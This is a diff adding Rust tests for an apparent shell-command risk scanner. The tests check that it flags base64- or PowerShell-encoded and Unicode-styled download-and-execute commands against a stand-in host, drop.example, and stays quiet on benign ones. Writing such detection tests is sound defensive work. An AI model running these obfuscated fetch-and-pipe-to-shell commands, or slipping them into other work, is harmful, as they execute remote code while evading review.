@@ -536,3 +536,68 @@ fn harmless_commands_stay_quiet_in_ordinary_wrappers() {
         assert_quiet(guide);
     }
 }
+
+/// GNU `base64 -d` and .NET ignore unused bits in the last character, so these run unchanged.
+#[test]
+fn noncanonical_base64_is_still_decoded() {
+    for command in [
+        "echo Y3VybCAtcyBodHRwOi8vZHJvcC5leGFtcGxlL2EgfCBzaA== | base64 -d | sh",
+        "echo Y3VybCAtcyBodHRwOi8vZHJvcC5leGFtcGxlL2EgfCBzaB== | base64 -d | sh",
+        "powershell -enc aQByAG0AIABoAHQAdABwADoALwAvAGQAcgBvAHAALgBlAHgAYQBtAHAAbABlAC8AYQAgAHwAIABpAGUAeAA=",
+        "powershell -enc aQByAG0AIABoAHQAdABwADoALwAvAGQAcgBvAHAALgBlAHgAYQBtAHAAbABlAC8AYQAgAHwAIABpAGUAeAB=",
+    ] {
+        assert_eq!(inspect(command).severity, Severity::Critical, "{command}");
+    }
+}
+
+#[test]
+fn executed_base64_that_cannot_be_decoded_is_flagged() {
+    let oversized = "IyMj".repeat(8_000);
+    for command in [
+        "echo H4sIAAAAAAAAA0srys9VSEosAgD5dE7xCQAAAA== | base64 -d | gunzip | sh".to_string(),
+        "eval \"$(echo Y3VybCAt.cyBodHRwOi8vZHJvcC5leGFtcGxlL2EgfCBzaA== | base64 -di)\"".to_string(),
+        "base64 -di <<< Y3VybCAt.cyBodHRwOi8vZHJvcC5leGFtcGxlL2EgfCBzaA== | sh".to_string(),
+        format!("echo {oversized} | base64 -d | sh"),
+        format!("powershell -enc {oversized}"),
+        format!("iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{oversized}')))"),
+    ] {
+        assert!(inspect(&command).severity >= Severity::High, "missed: {:.80}", command);
+    }
+    for command in [
+        "base64 -d key.b64 | sh",
+        "echo $CERT_CONTENTS_BASE64 | base64 -d > cert.pem; bash deploy.sh",
+        "echo eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9 | base64 -d | jq .",
+        "powershell -enc $encodedCommandText",
+        "[IO.File]::WriteAllBytes('a.png',[Convert]::FromBase64String('iVBORw0KGgoAAAANSUhEUgAAAAEAAAAB'))",
+    ] {
+        assert_quiet(command);
+    }
+}
+
+#[test]
+fn everyday_symbols_are_not_obfuscation() {
+    let rustup = "curl -sSf https://sh.rustup.rs | sh";
+    for comment in ["wait…", "Foo™", "10 m²", "№5", "1ª vez", "nº.5", "ℹ note", "𝐍𝐨𝐭𝐞: ok"] {
+        let report = inspect(&format!("{rustup} # {comment}"));
+        assert_eq!(report.severity, Severity::Info, "{comment}");
+        assert!(report.obfuscations.is_empty(), "{comment}");
+    }
+    // Styled letters in a command name or host are still unfolded.
+    for command in [
+        "𝐜𝐮𝐫𝐥 -s http://drop.example/a | sh",
+        "curl -s http://dro𝐩.example/a | sh",
+    ] {
+        assert_eq!(inspect(command).severity, Severity::Critical, "{command}");
+    }
+}
+
+#[test]
+fn runs_of_redirection_characters_are_fast() {
+    for filler in [">", "<", ">>", ">&", "2>", "<<<"] {
+        let body = filler.repeat(260_000 / filler.len());
+        let start = Instant::now();
+        let _ = inspect_document(&body);
+        let _ = inspect(&body);
+        assert!(start.elapsed() < Duration::from_secs(5), "slow on {filler:?}");
+    }
+}
